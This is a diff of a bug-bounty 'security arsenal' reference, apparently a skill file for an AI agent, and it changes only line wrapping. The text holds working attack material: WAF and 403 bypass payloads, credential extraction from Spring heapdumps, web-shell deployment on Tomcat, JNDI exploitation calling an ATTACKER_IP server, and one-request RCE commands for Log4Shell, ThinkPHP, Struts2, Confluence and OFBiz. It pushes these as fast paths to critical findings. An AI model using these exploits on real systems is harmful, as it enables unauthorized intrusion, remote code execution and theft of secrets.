@@ -5,7 +5,10 @@ description: Security payloads, bypass tables, wordlists, gf pattern names, alwa
 
 # SECURITY ARSENAL
 
-**Before concluding a path is impossible, search first: web search, writeups, PoC/exploit repos, CVE/NVD, vendor docs — and your own knowledge of the technology. Record what you searched and what you found; only then may a hypothesis be deferred or killed..**
+**Before concluding a path is impossible, search first: web search, writeups,
+PoC/exploit repos, CVE/NVD, vendor docs — and your own knowledge of the
+technology. Record what you searched and what you found; only then may a
+hypothesis be deferred or killed..**
 
 Payloads, bypass tables, wordlists, and submission rules.
 
@@ -556,7 +559,8 @@ Basic desync          → Capture victim's next request → Read their auth toke
 
 ## WAF BYPASS REFERENCE
 
-WAF bypass techniques compiled from disclosed bug bounty reports, PortSwigger, PayloadsAllTheThings, and public security research.
+WAF bypass techniques compiled from disclosed bug bounty reports, PortSwigger,
+PayloadsAllTheThings, and public security research.
 
 ### Soft Block Detection (200 OK ≠ Bypass)
 
@@ -565,8 +569,10 @@ WAF vendors often return **HTTP 200 OK with a block page** to confuse attackers:
 - Cloudflare JS challenge: `200 OK` + `cf-challenge-form` body
 - F5 BIG-IP: `200 OK` + "The requested URL was rejected" + `Support ID: xxxx`
 - Imperva: `200 OK` + CAPTCHA page + `_Incapsula_Resource`
-- Custom enterprise WAFs: `200 OK` + "Your request has been blocked. Log ID: WAF-..."
-- AWS + CloudFront custom error pages: may return `200` or `403` depending on config
+- Custom enterprise WAFs: `200 OK` + "Your request has been blocked. Log ID:
+  WAF-..."
+- AWS + CloudFront custom error pages: may return `200` or `403` depending on
+  config
 
 **Verdict system in `tools/bypass_403.sh`:**
 
@@ -579,10 +585,13 @@ WAF vendors often return **HTTP 200 OK with a block page** to confuse attackers:
 **401 and 500 are POSITIVE bypass signals:**
 
 - `401 Unauthorized` = you reached the auth middleware (past WAF edge)
-- `500 Internal Server Error` = payload triggered backend exception (SQLi/SSTI lead)
+- `500 Internal Server Error` = payload triggered backend exception (SQLi/SSTI
+  lead)
 - `502/503` = you reached origin (WAF forwarded the request)
 
-**Block baseline:** `bypass_403.sh` samples the target host with a known-bad XSS payload (`/?_waftest=<script>...`) before running probes. It stores the block response length. A bypass probe is only confirmed if:
+**Block baseline:** `bypass_403.sh` samples the target host with a known-bad XSS
+payload (`/?_waftest=<script>...`) before running probes. It stores the block
+response length. A bypass probe is only confirmed if:
 
 1. Status ∈ {200, 201, 204, 301, 302, **401, 500, 502, 503**}
 2. Body does NOT match vendor block signatures
@@ -599,7 +608,9 @@ WAF vendors often return **HTTP 200 OK with a block page** to confuse attackers:
 | AWS | Header: `X-Amzn-Trace-Id: Root=1-<hex-ts>-...` | Timestamp in hex |
 | Generic | Body: `Log ID: WAF-20240512-xxxx` | Include in bug report for triage |
 
-Log IDs extracted by `tools/bypass_403.sh` and `tools/waf_response_analyzer.py --classify`. Include them in reports — triage can verify directly from internal WAF logs.
+Log IDs extracted by `tools/bypass_403.sh` and `tools/waf_response_analyzer.py
+--classify`. Include them in reports — triage can verify directly from internal
+WAF logs.
 
 ### 403 Bypass Quick Reference
 
@@ -675,7 +686,8 @@ Log IDs extracted by `tools/bypass_403.sh` and `tools/waf_response_analyzer.py -
 | SQL operator | `=` | `LIKE` | Avoid `=` token |
 | Base64 XSS | `alert(1)` | `<svg onload=eval(atob('YWxlcnQoMSk='))>` | Bypass keyword filter |
 
-Generate all variants with: `tools/waf_encoder.py "<payload>" --class sqli|xss|generic`
+Generate all variants with: `tools/waf_encoder.py "<payload>" --class
+sqli|xss|generic`
 
 ### Content-Type Confusion
 
@@ -699,7 +711,8 @@ Generate all variants with: `tools/waf_encoder.py "<payload>" --class sqli|xss|g
 | Duplicate `filename=` param | Parser picks first value, scanner sees second |
 | CRLF/LF mix between parts | Strict-CRLF parser breaks, lenient parser continues |
 
-Generate variants with: `tools/multipart_mutator.py --file shell.aspx --field file`
+Generate variants with: `tools/multipart_mutator.py --file shell.aspx --field
+file`
 
 ### Origin Server Discovery (Cloudflare Bypass)
 
@@ -738,7 +751,9 @@ Got 403?
 
 ### Junk Character Injection (Disrupt Tokenizers)
 
-WAFs use tokenizers that split on operators/delimiters. Injecting garbage between tokens breaks the token stream while the backend parser ignores the noise:
+WAFs use tokenizers that split on operators/delimiters. Injecting garbage
+between tokens breaks the token stream while the backend parser ignores the
+noise:
 
 ```
 <script>+-+-1-+-+alert(1)+-+-</script>
@@ -759,11 +774,14 @@ Backend normalizes full-width/Unicode chars to ASCII after WAF inspection:
 <!-- decoded: pr0mpt() — WAF misses because it's not "prompt" -->
 ```
 
-Full-width Unicode characters (U+FF01–U+FF5E) map to ASCII after NFKD normalization. Persian/Arabic digits (۰–۹) can replace Latin digits. Test by sending these and checking if the server normalizes before execution.
+Full-width Unicode characters (U+FF01–U+FF5E) map to ASCII after NFKD
+normalization. Persian/Arabic digits (۰–۹) can replace Latin digits. Test by
+sending these and checking if the server normalizes before execution.
 
 ### IBM037 / EBCDIC Charset Bypass
 
-IIS decodes `charset=ibm037` (EBCDIC) in POST bodies. WAFs typically only handle UTF-8/ASCII and skip decoding:
+IIS decodes `charset=ibm037` (EBCDIC) in POST bodies. WAFs typically only handle
+UTF-8/ASCII and skip decoding:
 
 ```http
 POST /login HTTP/1.1
@@ -780,11 +798,14 @@ encoded = payload.encode('ibm037')
 # Send encoded bytes in POST body
 ```
 
-**Why it works:** The WAF only decodes the body as UTF-8. The payload is invisible to pattern matching. IIS (and some other Windows backends) decode IBM037 natively before passing to the application.
+**Why it works:** The WAF only decodes the body as UTF-8. The payload is
+invisible to pattern matching. IIS (and some other Windows backends) decode
+IBM037 natively before passing to the application.
 
 ### JSON/XML Parser Differential (WAFFLED 2025)
 
-**JSON — 557 unique bypass variants confirmed against Cloudflare/ModSecurity/GCP Cloud Armor:**
+**JSON — 557 unique bypass variants confirmed against Cloudflare/ModSecurity/GCP
+Cloud Armor:**
 
 ```http
 # No Content-Type header — some WAFs skip inspection entirely
@@ -816,7 +837,9 @@ Host: target.com
 
 ### Hop-by-Hop Header Stripping
 
-List headers in `Connection:` to force intermediate proxies to strip them. If the WAF reads these headers for access decisions BEFORE the proxy strips them, the bypass is achieved:
+List headers in `Connection:` to force intermediate proxies to strip them. If
+the WAF reads these headers for access decisions BEFORE the proxy strips them,
+the bypass is achieved:
 
 ```http
 GET /admin HTTP/1.1
@@ -825,7 +848,9 @@ Connection: X-Forwarded-For, Keep-Alive
 X-Forwarded-For: legitimate-IP
 ```
 
-The proxy removes `X-Forwarded-For` before the request reaches the backend. Backend sees no XFF → defaults to allowing. WAF already blocked based on real IP, but now the backend has no IP to check.
+The proxy removes `X-Forwarded-For` before the request reaches the backend.
+Backend sees no XFF → defaults to allowing. WAF already blocked based on real
+IP, but now the backend has no IP to check.
 
 **Standard hop-by-hop headers (strippable by listing in Connection:):**
 
@@ -837,11 +862,13 @@ Non-standard but often strippable:
 Authorization, Cookie, X-Forwarded-For, X-Real-IP
 ```
 
-**Attack scenario:** WAF allows only trusted IPs via X-Forwarded-For. Forge XFF header + list it in Connection: → proxy strips it → backend trusts the request.
+**Attack scenario:** WAF allows only trusted IPs via X-Forwarded-For. Forge XFF
+header + list it in Connection: → proxy strips it → backend trusts the request.
 
 ### NGINX / Backend-Specific Path Bypass Characters
 
-Characters that NGINX passes through but the backend treats as a path terminator/separator, causing access control mismatches:
+Characters that NGINX passes through but the backend treats as a path
+terminator/separator, causing access control mismatches:
 
 | Backend | NGINX Version | Bypass Chars | Example |
 | --- | --- | --- | --- |
@@ -1380,7 +1407,8 @@ These are valid ONLY when combined with a chain that proves real impact:
 | Subdomain takeover | + OAuth redirect_uri registered at that subdomain | Critical |
 | GraphQL introspection | + auth bypass mutation or IDOR on node() | High |
 
-**Rule:** Build the chain first, confirm it works end-to-end, THEN report. Never report A and say "could chain with B" — prove it.
+**Rule:** Build the chain first, confirm it works end-to-end, THEN report. Never
+report A and say "could chain with B" — prove it.
 
 ---
 
@@ -1439,7 +1467,9 @@ sensitive.txt      # Sensitive paths (.env, config.json, backup, etc.)
 
 ## FRAMEWORK 1-DAY QUICK-WINS
 
-Enterprise frameworks ship known-CVE footguns. Recon fingerprints the stack — this section bridges fingerprint -> exact detection request -> exploit payload -> severity so a stack match becomes a fast Critical/High instead of a note.
+Enterprise frameworks ship known-CVE footguns. Recon fingerprints the stack —
+this section bridges fingerprint -> exact detection request -> exploit payload
+-> severity so a stack match becomes a fast Critical/High instead of a note.
 
 > **Why these pay:** a precise version fingerprint maps to a public CVE, and the PoC is a single request. This is the highest signal-per-minute work in the file — when `httpx`/`nuclei` flag Spring Boot, Tomcat, Confluence, ThinkPHP, etc., come straight here.
 
@@ -1465,7 +1495,8 @@ Enterprise frameworks ship known-CVE footguns. Recon fingerprints the stack — 
 
 ### Spring Boot Actuator (`/actuator/env`, `/heapdump`, `/gateway`)
 
-**Fingerprint:** `X-Application-Context` header, Whitelabel Error Page, `/actuator` returns a JSON link index.
+**Fingerprint:** `X-Application-Context` header, Whitelabel Error Page,
+`/actuator` returns a JSON link index.
 
 ```bash
 # Detection — enumerate exposed actuators (try both old and new base paths)
@@ -1487,7 +1518,8 @@ strings heap.hprof | grep -iE 'password|secret|aws_|api[_-]?key|jdbc:|authorizat
 # Basic-Auth blobs, session tokens. Each extracted live credential = its own finding.
 ```
 
-**Exploit — `/env` write -> RCE (Critical, when POST is allowed on older Boot 1.x/2.x):**
+**Exploit — `/env` write -> RCE (Critical, when POST is allowed on older Boot
+1.x/2.x):**
 
 ```bash
 # 1. Point a property at an attacker-controlled XML/YAML to trigger remote bean load
@@ -1503,7 +1535,8 @@ curl -s "https://target.com/actuator/refresh" -X POST
 
 ### Spring SpEL Injection
 
-**Fingerprint:** Spring app reflecting a parameter into an expression sink (route conditions, `@Value`, query builders, error templates).
+**Fingerprint:** Spring app reflecting a parameter into an expression sink
+(route conditions, `@Value`, query builders, error templates).
 
 ```bash
 # Detection — math eval differential. ${...} and #{...} are DIFFERENT engines, do not conflate them.
@@ -1529,7 +1562,8 @@ curl -s "https://target.com/path?x=%24%7B7*7%7D"        # ${7*7} -> 49 = propert
 
 ### Spring Cloud Gateway — SpEL Code Injection (CVE-2022-22947)
 
-**Fingerprint:** Spring Cloud Gateway 3.0.0–3.0.6 / 3.1.0 with the `gateway` actuator exposed.
+**Fingerprint:** Spring Cloud Gateway 3.0.0–3.0.6 / 3.1.0 with the `gateway`
+actuator exposed.
 
 ```bash
 curl -s -o /dev/null -w "%{http_code}\n" "https://target.com/actuator/gateway/routes"   # 200 = exposed
@@ -1555,7 +1589,9 @@ curl -s -X DELETE "https://target.com/actuator/gateway/routes/poc"
 
 ### Log4Shell — Log4j JNDI (CVE-2021-44228)
 
-**Fingerprint:** any Java app that logs user input — User-Agent, `X-Api-Version`, `Referer`, username fields, search boxes. No version banner needed; spray the marker and watch for a callback.
+**Fingerprint:** any Java app that logs user input — User-Agent,
+`X-Api-Version`, `Referer`, username fields, search boxes. No version banner
+needed; spray the marker and watch for a callback.
 
 ```bash
 # Detection — OAST DNS/LDAP callback. Use interactsh-client / Burp Collaborator for OAST.
@@ -1574,7 +1610,9 @@ curl -s "https://target.com/" \
 
 ### Fastjson / Jackson AutoType (JNDI Deserialization)
 
-**Fingerprint:** Java API that parses a JSON request body and reflects/echoes it; sending an extra `@type` key changes behavior or errors with `autoType is not support`.
+**Fingerprint:** Java API that parses a JSON request body and reflects/echoes
+it; sending an extra `@type` key changes behavior or errors with `autoType is
+not support`.
 
 ```bash
 # Detection — DNS probe via JdbcRowSetImpl (works <= 1.2.80 patterns; SafeMode off)
@@ -1586,7 +1624,8 @@ curl -s "https://target.com/api/x" -H "Content-Type: application/json" -d '{
 # OAST DNS hit = AutoType reachable. Jackson equivalent abuses polymorphic @class / enableDefaultTyping.
 ```
 
-**Exploit (Critical, RCE):** stand up a malicious JNDI server, then point `dataSourceName` at it.
+**Exploit (Critical, RCE):** stand up a malicious JNDI server, then point
+`dataSourceName` at it.
 
 ```bash
 # JNDI-Exploit-Kit / rogue-jndi serves an LDAP/RMI ref that returns an RCE gadget
@@ -1600,7 +1639,8 @@ java -jar JNDIExploit.jar -i ATTACKER_IP
 
 ### ThinkPHP 5.x RCE (`invokefunction`)
 
-**Fingerprint:** PHP app, `?s=` routing in URLs, `think\` namespace in errors, `Set-Cookie: PHPSESSID`. Affected: 5.0.5–5.0.22 and 5.1.x before 5.1.31.
+**Fingerprint:** PHP app, `?s=` routing in URLs, `think\` namespace in errors,
+`Set-Cookie: PHPSESSID`. Affected: 5.0.5–5.0.22 and 5.1.x before 5.1.31.
 
 ```bash
 # Detection + RCE in one shot (5.0.x) — reflected command output = confirmed
@@ -1620,7 +1660,9 @@ curl -s "https://target.com/?s=index/\think\app/invokefunction&function=call_use
 
 ### Flask / Werkzeug Debug Console (PIN Regeneration)
 
-**Fingerprint:** `Server: Werkzeug/...` header, an interactive traceback page on error, or `/console` returning a PIN prompt — means `debug=True` shipped to prod.
+**Fingerprint:** `Server: Werkzeug/...` header, an interactive traceback page on
+error, or `/console` returning a PIN prompt — means `debug=True` shipped to
+prod.
 
 ```bash
 # Detection — does the debug console exist?
@@ -1628,8 +1670,10 @@ curl -s "https://target.com/console" | grep -i 'pin\|werkzeug\|interactive'
 # Trigger a traceback to confirm debug mode (any 500-inducing input)
 ```
 
-**Exploit (Critical, RCE) — regenerate the PIN when you also have an LFI / path traversal:**
-The PIN is deterministic from local files. With an LFI primitive (see Path Traversal payloads) read the six inputs, then reproduce the PIN offline:
+**Exploit (Critical, RCE) — regenerate the PIN when you also have an LFI / path
+traversal:**
+The PIN is deterministic from local files. With an LFI primitive (see Path
+Traversal payloads) read the six inputs, then reproduce the PIN offline:
 
 ```bash
 # Leak the PIN ingredients via LFI:
@@ -1649,7 +1693,8 @@ The PIN is deterministic from local files. With an LFI primitive (see Path Trave
 
 ### Tomcat Manager — Weak Creds + WAR Deploy / PUT Write
 
-**Fingerprint:** `Server: Apache-Coyote/1.1`, `JSESSIONID` cookie, `/manager/html` prompts Basic-Auth.
+**Fingerprint:** `Server: Apache-Coyote/1.1`, `JSESSIONID` cookie,
+`/manager/html` prompts Basic-Auth.
 
 ```bash
 # Detection — default/weak manager creds (try the classic shortlist, throttle to respect rate limits)
@@ -1666,7 +1711,8 @@ curl -s -u USER:PASS -T shell.war "https://target.com/manager/text/deploy?path=/
 curl -s "https://target.com/poc/shell.jsp?cmd=id"
 ```
 
-**Exploit B (Critical, RCE) — PUT JSP write, CVE-2017-12615 (Windows, `readonly=false`):**
+**Exploit B (Critical, RCE) — PUT JSP write, CVE-2017-12615 (Windows,
+`readonly=false`):**
 
 ```bash
 curl -s -X PUT "https://target.com/poc.jsp/" --data-binary @shell.jsp   # trailing slash bypasses block
@@ -1679,7 +1725,9 @@ curl -s "https://target.com/poc.jsp?cmd=id"
 
 ### Struts2 OGNL (S2-045 / S2-046, CVE-2017-5638)
 
-**Fingerprint:** `.action` / `.do` URLs, `Struts` in stack traces, OGNL artifacts. S2-045 lives in the Jakarta multipart parser via a malicious `Content-Type`.
+**Fingerprint:** `.action` / `.do` URLs, `Struts` in stack traces, OGNL
+artifacts. S2-045 lives in the Jakarta multipart parser via a malicious
+`Content-Type`.
 
 ```bash
 # Detection + RCE (S2-045) — command output reflected in a custom header
@@ -1693,7 +1741,9 @@ curl -s -D - "https://target.com/index.action" \
 
 ### Apache OFBiz — Unauthenticated RCE (CVE-2023-49070 / CVE-2024-45195)
 
-**Fingerprint:** `/control/main`, `OFBiz` in the title/headers, `/webtools/control/...` paths. Affected: < 18.12.10 (XML-RPC chain) and < 18.12.16 (view-auth bypass chain).
+**Fingerprint:** `/control/main`, `OFBiz` in the title/headers,
+`/webtools/control/...` paths. Affected: < 18.12.10 (XML-RPC chain) and <
+18.12.16 (view-auth bypass chain).
 
 ```bash
 # Detection — is the auth-bypass view reachable? (override params force an unauthenticated screen render)
@@ -1702,7 +1752,11 @@ curl -sk "https://target.com/webtools/control/ViewBlogArticle?USERNAME=&PASSWORD
 curl -sk -o /dev/null -w "%{http_code}\n" "https://target.com/webtools/control/xmlrpc"
 ```
 
-**Exploit (Critical, unauthenticated RCE):** the auth bypass (`requirePasswordChange=Y` / empty-creds override) reaches a screen that renders a Groovy program; chain to `ProgramExport`/XML-RPC deserialization to run a command. Use the public PoCs (jakabakos/Apache-OFBiz-Authentication-Bypass) to drive the request set, then confirm with an OAST callback or reflected output.
+**Exploit (Critical, unauthenticated RCE):** the auth bypass
+(`requirePasswordChange=Y` / empty-creds override) reaches a screen that renders
+a Groovy program; chain to `ProgramExport`/XML-RPC deserialization to run a
+command. Use the public PoCs (jakabakos/Apache-OFBiz-Authentication-Bypass) to
+drive the request set, then confirm with an OAST callback or reflected output.
 
 > **Submittable:** proven command execution via the bypass chain. **N/A:** login page reachable but the override params still demand auth (patched ≥ 18.12.16).
 
@@ -1710,7 +1764,8 @@ curl -sk -o /dev/null -w "%{http_code}\n" "https://target.com/webtools/control/x
 
 ### Confluence / Atlassian OGNL (CVE-2022-26134)
 
-**Fingerprint:** `X-Confluence-Request-Time` header, `/wiki` base, Atlassian footer. Pre-auth OGNL injection — the URL namespace is evaluated as OGNL.
+**Fingerprint:** `X-Confluence-Request-Time` header, `/wiki` base, Atlassian
+footer. Pre-auth OGNL injection — the URL namespace is evaluated as OGNL.
 
 ```bash
 # Detection + RCE — command output returned in the X-Cmd-Response header (one request)
